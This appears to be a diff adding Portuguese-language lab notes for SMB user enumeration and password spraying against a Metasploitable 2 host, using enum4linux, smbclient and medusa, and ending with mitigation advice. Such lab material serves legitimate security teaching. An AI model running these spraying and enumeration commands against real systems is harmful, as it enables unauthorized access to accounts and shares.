@@ -1,0 +1,23 @@
+# O comando abaixo faz uma enumeração de usuários e compartilhamentos usando password spraying no SMB 
+enum4linux -U 192.168.15.23
+
+smbclient -L //192.168.15.23 -N -m NT1
+
+#Compare os usuários encontrados com a lista de laboratório. Para o spraying, utilize uma única senha
+#por rodada, evitando bloqueios de conta:
+
+medusa -h 192.168.15.23 \
+  -U wordlists/usuarios.txt \
+  -p '123456' -M smbnt -t 1 -T 1
+
+# O módulo smbnt é voltado ao SMB legado, compatível com o cenário Metasploitable 2. Uma falha pode indicar credencial 
+#incorreta, serviço indisponível ou incompatibilidade de protocolo; não significa necessariamente que a conta não existe.
+
+# Valide uma credencial identificada sem colocar a senha na linha de comando:
+smbclient //192.168.15.23/SHARE -U usuario -m NT1
+
+# Substitua SHARE e usuario pelos valores realmente encontrados. Após autenticar, use ls para verificar 
+#somente a listagem autorizada e exit para sair.
+
+# Mitigação: desabilitar SMBv1, utilizar SMBv2/3, restringir o acesso às portas 139/445, desabilitar 
+#acesso anônimo, adotar senhas fortes e monitorar falhas de autenticação.
